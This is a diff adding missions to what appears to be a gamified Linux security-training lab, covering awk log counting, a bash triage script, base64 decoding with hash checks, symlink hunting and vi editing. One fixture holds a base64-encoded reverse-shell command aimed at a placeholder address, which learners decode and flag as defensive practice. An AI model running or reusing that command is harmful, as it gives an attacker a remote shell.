@@ -2,6 +2,7 @@
 // include the solution commands (those live in solutions.js for the test).
 
 import { ANALYST, BASE_PROCS, LAB_NOW, buildFs, peek } from './engine.js';
+import { b64encode, sha256 } from './hash.js';
 
 const HINT_COST = 15;
 
@@ -10,6 +11,9 @@ function d(path, mode, uid, gid) {
 }
 function f(path, mode, uid, gid, content, mtime) {
   return { path, type: 'file', mode, uid, gid, content, mtime };
+}
+function link(path, target, uid, gid) {
+  return { path, type: 'link', target, mode: 0o777, uid, gid };
 }
 
 function base() {
@@ -407,6 +411,87 @@ export const MISSIONS = [
     ],
   },
   {
+    id: 'ip-census',
+    title: 'IP Census',
+    tier: 'Hunter',
+    xp: 160,
+    summary: 'Count every source address with an awk array.',
+    briefing: 'The access log at /var/log/nginx/access.log is the same shape as before: IP method path status. Count the rows per IP with an awk array and write the counts to /home/analyst/census.txt. One of the addresses appears four times. That address is the one to remember.',
+    debrief: 'c[$1]++ creates an associative array. END runs after the last line, and for (ip in c) walks the keys. print c[ip], ip writes the count and the address. That is the usual way to rank talkers without leaving awk.',
+    ...scenario([
+      d('/var/log/nginx', 0o755, 0, 0),
+      f('/var/log/nginx/access.log', 0o644, 0, 0, [
+        '203.0.113.10 GET /admin 404',
+        '203.0.113.10 GET /admin 404',
+        '10.0.0.5 GET / 200',
+        '203.0.113.10 GET /login 401',
+        '198.51.100.9 GET / 200',
+        '203.0.113.10 GET /admin 404',
+        '',
+      ].join('\n')),
+    ]),
+    objectives: [
+      {
+        id: 'array',
+        text: 'Use an awk array to count IP addresses into census.txt',
+        hints: [
+          'Increment with c[$1]++. Print from END with for (ip in c).',
+          "awk '{c[$1]++} END {for (ip in c) print c[ip], ip}' /var/log/nginx/access.log > census.txt",
+        ],
+        explain: 'The array key is the IP and the value is how many times it appeared. 203.0.113.10 was counted four times.',
+        check: (s) => {
+          const body = text(s, '/home/analyst/census.txt') || '';
+          return body.includes('4 203.0.113.10') && inv(s).some((i) => i.argv[0] === 'awk' && i.argv.some((a) => a.includes('for')));
+        },
+      },
+      {
+        id: 'note',
+        text: 'Save the address counted 4 times to /home/analyst/top-ip.txt',
+        hints: ['It is the key whose value is 4.', 'echo 203.0.113.10 > /home/analyst/top-ip.txt'],
+        explain: 'top-ip.txt is the indicator you would hand off. The array told you the count. The echo just records the answer.',
+        check: (s) => (text(s, '/home/analyst/top-ip.txt') || '').trim() === '203.0.113.10',
+      },
+    ],
+  },
+  {
+    id: 'triage-script',
+    title: 'Triage Script',
+    tier: 'Hunter',
+    xp: 170,
+    summary: 'Write a small bash loop that flags logs containing failed logins.',
+    briefing: 'Write an executable script at /home/analyst/triage.sh. It should loop over /var/log/auth.log and, if a file contains the word Failed, write that path to /home/analyst/alert.txt. Run it with ./triage.sh so the execute bit is what lets it start.',
+    debrief: 'if and for are shell compound commands. The condition is a command: grep -q is quiet and only reports success or failure through $?. ./triage.sh runs the file in a subshell, and only if it is executable. source would have run it in this shell instead.',
+    ...scenario([
+      f('/var/log/auth.log', 0o644, 0, 0, 'Failed password for root from 203.0.113.80 port 22 ssh2\nAccepted password for analyst from 10.0.0.8 port 22 ssh2\n'),
+    ]),
+    objectives: [
+      {
+        id: 'script',
+        text: 'Create triage.sh with a for loop and an if',
+        hints: [
+          'A one-line script is enough. Quote it so $f is stored for later.',
+          "echo 'for f in /var/log/auth.log; do if grep -q Failed \"$f\"; then echo \"$f\" > /home/analyst/alert.txt; fi; done' > triage.sh",
+        ],
+        explain: 'The file is a program now. for walks the path, if tests grep -q, and echo records the hit.',
+        check: (s) => {
+          const body = text(s, '/home/analyst/triage.sh') || '';
+          return body.includes('for') && body.includes('if') && body.includes('grep');
+        },
+      },
+      {
+        id: 'run',
+        text: 'Make the script executable and run ./triage.sh',
+        hints: ['chmod +x adds the execute bit. ./triage.sh refuses to start without it.', 'chmod +x triage.sh then ./triage.sh'],
+        explain: 'The kernel (here, the lab) checks the execute bit before it will run a file by path. alert.txt now names the log that contained Failed.',
+        check: (s) => {
+          const script = peek(s, '/home/analyst/triage.sh');
+          const alert = text(s, '/home/analyst/alert.txt') || '';
+          return !!script && (script.mode & 0o111) !== 0 && alert.includes('/var/log/auth.log');
+        },
+      },
+    ],
+  },
+  {
     id: 'planted-cron',
     title: 'Planted Cron',
     tier: 'Operator',
@@ -615,6 +700,36 @@ export const MISSIONS = [
     ],
   },
   {
+    id: 'encoded-drop',
+    title: 'Encoded Drop',
+    tier: 'Hunter',
+    xp: 150,
+    summary: 'Decode a base64 payload and check it against a published hash.',
+    briefing: 'An attacker left payload.b64 in your home. Decode it to /home/analyst/payload.txt. drop.bin is supposed to be a known-good file. SHA256SUMS sits beside it. Confirm the hash with sha256sum -c.',
+    debrief: 'base64 is just an encoding, not encryption. Anyone can decode it. sha256sum -c reads lines of "hash  filename" and prints OK only when the bytes match. A mismatch means the file was swapped.',
+    ...scenario([
+      f('/home/analyst/payload.b64', 0o644, 1000, 1000, b64encode('bash -i >& /dev/tcp/203.0.113.50/4444\n') + '\n'),
+      f('/home/analyst/drop.bin', 0o644, 1000, 1000, 'known-good package\n'),
+      f('/home/analyst/SHA256SUMS', 0o644, 1000, 1000, sha256('known-good package\n') + '  drop.bin\n'),
+    ]),
+    objectives: [
+      {
+        id: 'decode',
+        text: 'Decode payload.b64 into payload.txt and find the callback address',
+        hints: ['base64 -d reads encoded text. Redirect the plain text into a new file.', 'base64 -d payload.b64 > payload.txt'],
+        explain: 'The decoded text is a reverse shell aimed at 203.0.113.50. Encoding hid it from a casual cat of the original file.',
+        check: (s) => (text(s, '/home/analyst/payload.txt') || '').includes('203.0.113.50'),
+      },
+      {
+        id: 'hash',
+        text: 'Check drop.bin against SHA256SUMS',
+        hints: ['sha256sum -c LIST verifies every line.', 'sha256sum -c SHA256SUMS'],
+        explain: 'OK means the bytes still match the published checksum. That is the check you run before you trust a tool you downloaded.',
+        check: (s) => inv(s).some((i) => i.argv[0] === 'sha256sum' && i.argv.includes('-c') && i.stdout.includes('OK')),
+      },
+    ],
+  },
+  {
     id: 'suid-hunt',
     title: 'SUID Hunt',
     tier: 'Hunter',
@@ -642,6 +757,42 @@ export const MISSIONS = [
         hints: ['Root owns the file, so rm needs sudo. Only delete the one under /usr/local.', 'sudo rm /usr/local/bin/.updater'],
         explain: 'The backdoor is gone. passwd is still SUID, which is what lets a normal user change their own password safely.',
         check: (s) => !peek(s, '/usr/local/bin/.updater') && modeOf(s, '/usr/bin/passwd') === 0o4755,
+      },
+    ],
+  },
+  {
+    id: 'false-link',
+    title: 'False Trail',
+    tier: 'Hunter',
+    xp: 150,
+    summary: 'A command in the path is a symlink. Inspect it with stat and remove it.',
+    briefing: '/usr/local/bin/backup is not the program it pretends to be. Use stat and find -type l to see where it points, then remove the link. Do not delete /tmp/evil.sh. That file is evidence.',
+    debrief: 'Symbolic links are another name for a path. stat shows the link itself and its target. find -type l lists links without following them. rm removes the link, not the file it points at, which is why the payload in /tmp is still there.',
+    ...scenario([
+      f('/tmp/evil.sh', 0o755, 0, 0, '#!/bin/sh\necho pwned from the symlink\n'),
+      link('/usr/local/bin/backup', '/tmp/evil.sh', 0, 0),
+    ]),
+    objectives: [
+      {
+        id: 'stat',
+        text: 'stat the backup command and read its target',
+        hints: ['stat prints the type and, for a link, the target.', 'stat /usr/local/bin/backup'],
+        explain: 'The type is a symbolic link and the target is /tmp/evil.sh. Running backup would have run that script.',
+        check: (s) => inv(s).some((i) => i.argv[0] === 'stat' && i.stdout.includes('symbolic link') && i.stdout.includes('/tmp/evil.sh')),
+      },
+      {
+        id: 'find',
+        text: 'Find symbolic links under /usr/local',
+        hints: ['-type l matches a link.', 'find /usr/local -type l'],
+        explain: 'find -type l does not follow the link, so the planted name shows up even though the real file lives in /tmp.',
+        check: (s) => inv(s).some((i) => i.argv[0] === 'find' && i.argv.includes('-type') && i.argv.includes('l') && i.stdout.includes('/usr/local/bin/backup')),
+      },
+      {
+        id: 'remove',
+        text: 'Remove the link and leave /tmp/evil.sh in place',
+        hints: ['The directory is root-owned, so rm needs sudo. rm deletes the link, not /tmp/evil.sh.', 'sudo rm /usr/local/bin/backup'],
+        explain: 'backup is gone from /usr/local/bin. The evidence script is still in /tmp.',
+        check: (s) => !peek(s, '/usr/local/bin/backup') && !!peek(s, '/tmp/evil.sh'),
       },
     ],
   },
@@ -845,7 +996,7 @@ export const MISSIONS = [
         id: 'open',
         text: 'Open sshd_config in nano, vi, or vim',
         hints: ['The file is root-owned, so the editor needs sudo.', 'sudo nano /etc/ssh/sshd_config'],
-        explain: 'The editor loaded the live file. vi and vim are the same screen in this lab, with a note instead of modal keys.',
+        explain: 'nano is the simple editor: change the text and press Save. vi and vim are modal and have their own mission.',
         check: (s) => inv(s).some((i) => i.argv.includes('nano') || i.argv.includes('vi') || i.argv.includes('vim')),
       },
       {
@@ -856,6 +1007,40 @@ export const MISSIONS = [
         check: (s) => {
           const body = text(s, '/etc/ssh/sshd_config') || '';
           return body.includes('PermitRootLogin no') && !body.includes('PermitRootLogin yes') && body.includes('Port 22');
+        },
+      },
+    ],
+  },
+  {
+    id: 'vi-gate',
+    title: 'Modal Edit',
+    tier: 'Responder',
+    xp: 160,
+    summary: 'Change a config in vi command mode and write it with :wq.',
+    briefing: 'gate.conf in your home still says PermitRootLogin yes. Open it with vi or vim. You are in normal mode. Use :%s/yes/no/g to replace every yes, then :wq to write and quit. Esc leaves insert mode if you go there. The phone has Esc and : buttons.',
+    debrief: 'vi starts in normal mode, where keys are commands. i, a, and o enter insert mode, and Esc returns. : opens the command line: :w writes, :q quits, :wq does both, and :%s/old/new/g replaces on every line. That substitute is how you fix a setting without retyping the file.',
+    ...scenario([
+      f('/home/analyst/gate.conf', 0o644, 1000, 1000, '# gate\nPermitRootLogin yes\nPasswordAuthentication yes\n'),
+    ]),
+    objectives: [
+      {
+        id: 'open',
+        text: 'Open gate.conf in vi or vim',
+        hints: ['vi file opens the modal editor.', 'vi gate.conf'],
+        explain: 'Normal mode is the default. Nothing you type is inserted until you press i, a, A, I, or o.',
+        check: (s) => inv(s).some((i) => i.argv[0] === 'vi' || i.argv[0] === 'vim' || (i.argv[0] === 'sudo' && (i.argv.includes('vi') || i.argv.includes('vim')))),
+      },
+      {
+        id: 'write',
+        text: 'Replace yes with no and save with :wq',
+        hints: [
+          'From normal mode, type :%s/yes/no/g and press Enter, then :wq.',
+          ':%s/yes/no/g replaces every yes. :wq writes the file and quits.',
+        ],
+        explain: ':%s walks every line. :wq is write and quit. The file on disk now refuses root login, and PasswordAuthentication was changed too because it also said yes.',
+        check: (s) => {
+          const body = text(s, '/home/analyst/gate.conf') || '';
+          return body.includes('PermitRootLogin no') && !/yes/.test(body);
         },
       },
     ],
